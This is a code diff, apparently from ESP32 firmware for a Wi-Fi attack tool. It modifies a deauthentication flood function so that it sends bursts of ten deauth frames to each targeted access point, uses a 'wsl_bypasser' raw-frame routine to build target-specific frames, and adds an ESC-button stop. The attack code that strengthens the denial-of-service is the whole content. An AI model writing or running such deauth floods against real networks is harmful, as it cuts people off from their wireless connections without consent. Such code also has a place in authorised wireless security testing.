@@ -1093,6 +1093,7 @@ void deauthFloodAttackDuration(uint32_t duration_s) {
     uint32_t duration_ms = duration_s * 1000;
 
     serialDevice->println("Starting deauth flood for " + String(duration_s) + " seconds on " + String(ap_records.size()) + " networks.");
+    serialDevice->println("Press device ESC button to stop.");
 
     while (millis() - startTime < duration_ms) {
         for (const auto &record : ap_records) {
@@ -1101,14 +1102,18 @@ void deauthFloodAttackDuration(uint32_t duration_s) {
                 continue;
             }
 
-            esp_wifi_set_channel(record.primary, WIFI_SECOND_CHAN_NONE);
+            // This is the crucial part: prepare the deauth frame with the BSSID of the target
+            wsl_bypasser_send_raw_frame(&record, record.primary);
             
-            // The original function sends 3 frames per call.
-            send_raw_frame(deauth_frame, sizeof(deauth_frame_default));
-            vTaskDelay(2 / portTICK_PERIOD_MS); // Small delay between bursts
+            // Send a burst of deauth frames
+            for (int i = 0; i < 10; i++) {
+                send_raw_frame(deauth_frame, sizeof(deauth_frame_default));
+            }
+            vTaskDelay(2 / portTICK_PERIOD_MS); // Small delay between attacking different APs
+            if (check(EscPress)) break;
         }
-        // Check if time is up after cycling through all targets
-        if (millis() - startTime > duration_ms) break;
+        // Check if time is up or if user wants to exit
+        if (millis() - startTime > duration_ms || check(EscPress)) break;
     }
 
     wifi_atk_unsetWifi();
